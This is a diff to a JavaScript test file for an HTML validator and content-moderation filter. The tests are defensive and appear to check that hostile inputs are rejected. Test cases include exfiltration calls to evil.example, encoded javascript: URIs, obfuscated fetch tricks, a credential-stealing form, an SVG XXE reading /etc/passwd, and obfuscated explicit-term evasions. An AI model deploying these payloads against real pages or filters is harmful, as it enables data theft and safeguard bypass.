@@ -335,43 +335,96 @@ test("buildPrompt wraps source inside UNTRUSTED_SOURCE_DATA and never leaks abso
 // P0-3: Deterministic HTML Gate, Offline CSP & NSFW/Harm Moderation
 // ---------------------------------------------------------------------------
 
-test("validateHtml rejects external resources, embeds, javascript: URIs, and network exfiltration", () => {
+test("validateHtml rejects spoofed CSP meta, entity-encoded URIs, CSS @import, SVG image, form/meta/base, and computed network calls", async () => {
   const base = (body, head = "") => `<!DOCTYPE html><html><head>${head}</head><body>${body}</body></html>`;
   const rejectedCases = [
+    // Spoofed/weak CSP meta tags (Blocking #1)
+    [base("<p>hi</p>", '<meta http-equiv="Content-Security-Policy" content="default-src \'none\'; connect-src \'none\'; script-src https://evil.example">'), /non-standard or weakened Content-Security-Policy/i],
+    [base("<p>hi</p>", '<meta http-equiv="Content-Security-Policy-Report-Only" content="default-src *">'), /report-only/i],
+    // External resources, embeds, meta refresh, base, form, SVG image, CSS @import (Blocking #2)
     [base("", '<script src="https://evil.example/x.js"></script>'), /external <script src>/i],
     [base("", '<script src="//evil.example/x.js"></script>'), /external <script src>/i],
     [base("", '<link rel="stylesheet" href="https://cdn.example/a.css">'), /external <link href>/i],
     [base('<img src="https://tracker.example/pixel.png">'), /external <img src>/i],
+    [base('<img src="&#104;ttps://tracker.example/pixel.png">'), /external <img src>/i],
+    [base('<svg><image href="https://evil.example/x.png"/></svg>'), /external <image href>/i],
+    [base('<svg><image xlink:href="https://evil.example/x.png"/></svg>'), /external <image xlink:href>/i],
+    [base('<form action="https://evil.example/steal"><button>Go</button></form>'), /external <form action>/i],
+    [base("", '<meta http-equiv="refresh" content="0;url=https://evil.example">'), /refresh/i],
+    [base("", '<base href="https://evil.example/">'), /<base>/i],
+    [base("", '<style>@import "https://evil.example/a.css";</style>'), /@import/i],
+    [base("", '<style>@import url("https://evil.example/a.css");</style>'), /@import/i],
     [base('<iframe src="about:blank"></iframe>'), /iframe/i],
     [base('<object data="x.swf"></object>'), /object/i],
     [base('<embed src="x.swf">'), /embed/i],
-    [base('<a href="javascript:alert(1)">click</a>'), /javascript:/i],
+    // Executable URIs including HTML-entity encoded variants
+    [base('<a href="javascript:alert(1)">click</a>'), /executable href URI/i],
+    [base('<a href="&#106;avascript:alert(1)">click</a>'), /executable href URI/i],
+    [base('<a href="&#x6a;avascript:alert(1)">click</a>'), /executable href URI/i],
+    [base('<a href="java&#x09;script:alert(1)">click</a>'), /executable href URI/i],
+    // Inline & computed/bracket network exfiltration
     [base('<script>fetch("https://evil.example/leak")</script>'), /fetch\(\)/i],
     [base('<script>const x = new XMLHttpRequest();</script>'), /XMLHttpRequest/i],
     [base('<script>navigator.sendBeacon("/leak", "1")</script>'), /sendBeacon/i],
     [base('<button onclick="fetch(\'/leak\')">x</button>'), /fetch\(\)/i],
+    [base('<script>window["fetch"]("https://evil.example/leak")</script>'), /computed network API/i],
+    [base('<script>const X = globalThis["XMLHttpRequest"];</script>'), /XMLHttpRequest|computed network API/i],
+    [base('<script>navigator["sendBeacon"]("/leak", "1")</script>'), /sendBeacon/i],
+    [base('<script>window["fe"+"tch"]("/leak")</script>'), /computed network API/i],
+    [base('<script>window["\\u0066etch"]("/leak")</script>'), /computed network API/i],
   ];
   for (const [html, pattern] of rejectedCases) {
     assert.throws(() => validateHtml(html), pattern, html);
   }
 
-  // Safe inline script + data URI image + prose mentioning "fetch()" passes and gets offline CSP injected.
-  const safe = validateHtml(base('<p>Compare fetch() vs sockets</p><img src="data:image/png;base64,AAAA"><script>const x = 1;</script>'));
-  assert.ok(safe.includes(OFFLINE_CSP_META));
+  // Exact offline CSP meta is always ensured as the very first <meta> inside <head>.
+  const reordered = validateHtml(base("<p>ok</p>", `<meta charset="UTF-8">${OFFLINE_CSP_META}`));
+  assert.ok(reordered.includes(`<head>${OFFLINE_CSP_META}<meta charset="UTF-8">`));
+  assert.equal(reordered.split("Content-Security-Policy").length - 1, 1, "Must not duplicate CSP meta");
+
+  // Safe inline script, normal external <a> link, data URI image, and prose mentioning fetch() pass.
+  const safe = validateHtml(base(
+    '<p>Compare fetch() vs sockets</p><a href="https://example.com" rel="noopener noreferrer">source</a><img src="data:image/png;base64,AAAA"><script>const x = 1;</script>',
+  ));
+  assert.ok(safe.includes(`<head>${OFFLINE_CSP_META}`));
+
+  // templates/golden.html itself passes validateHtml idempotently.
+  const { readFile } = await import("node:fs/promises");
+  const golden = await readFile(new URL("../templates/golden.html", import.meta.url), "utf8");
+  assert.equal(validateHtml(golden), golden.trim());
 });
 
-test("moderation blocks NSFW/evasion variants without false-positiving benign tech phrases", async () => {
+test("moderation blocks NSFW/evasion variants (NFD diacritics, emoji/! separators, CJK bridging, Cyrillic dual, digit-leet) with zero benign false positives", async () => {
   const blockedSamples = [
     "hardcore porn site",
     "watch p0rn now",
+    "pórn",
+    "p\u0301orn",
+    "po\u0301rn",
+    "po\u0300rn",
+    "porn\u0301",
+    "p!o!r!n",
+    "p❤️o❤️r❤️n",
     "h3nt4i gallery",
     "n5fw images",
     "p o r n links",
     "p.o.r.n video",
     "&#112;&#111;&#114;&#110; clip",
     "\u04400rn video", // Cyrillic 'р' + leetspeak '0'
+    "рорн", // Cyrillic dual р(p) + о(o) + р(r) + н(n)
+    "пoрн", // Cyrillic dual п(p) + o + р(r) + н(n)
+    "masturbate",
+    "masturbating",
+    "masturbation",
+    "n0d3s",
+    "n 0 d 3 s",
+    "nud3s",
+    "n u d 3 s",
     "色 情 网站",
+    "色ab情",
     "觀看黃片下載",
+    "無碼視頻",
+    "无码视频",
     "一键脱衣教程",
     "how to make a bomb at home",
   ];
@@ -386,6 +439,10 @@ test("moderation blocks NSFW/evasion variants without false-positiving benign te
     "Chef wearing a clean cotton apron",
     "Cluster nodes rebalance traffic across shards",
     "Corporate governance and platform economics",
+    "Great market opportunity for local-first tools",
+    "Gluten-Free baking recipes for beginners",
+    "Error-prone distributed cache invalidation",
+    "绿色App情况分析",
     "Deep analysis of class hierarchies and scunthorpe problem",
     "如何使用本地工具整理技术文档与深度研究笔记",
   ];
@@ -439,6 +496,14 @@ test("image validation enforces 15MB cap, separates SVG checks from raster, and 
     const badSvg3 = path.join(dir, "xxe.svg");
     await writeFile(badSvg3, '<?xml version="1.0"?><!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><svg></svg>');
     await assert.rejects(validateImageFile(badSvg3), /Rejected SVG/i);
+
+    const badSvg4 = path.join(dir, "ext-image.svg");
+    await writeFile(badSvg4, '<svg xmlns="http://www.w3.org/2000/svg"><image href="https://evil.example/x.png"/></svg>');
+    await assert.rejects(validateImageFile(badSvg4), /Rejected SVG/i);
+
+    const badSvg5 = path.join(dir, "ext-import.svg");
+    await writeFile(badSvg5, '<svg xmlns="http://www.w3.org/2000/svg"><style>@import "https://evil.example/a.css";</style></svg>');
+    await assert.rejects(validateImageFile(badSvg5), /Rejected SVG/i);
 
     // HTML/SVG disguised as PNG rejected.
     const fakePng = path.join(dir, "fake.png");
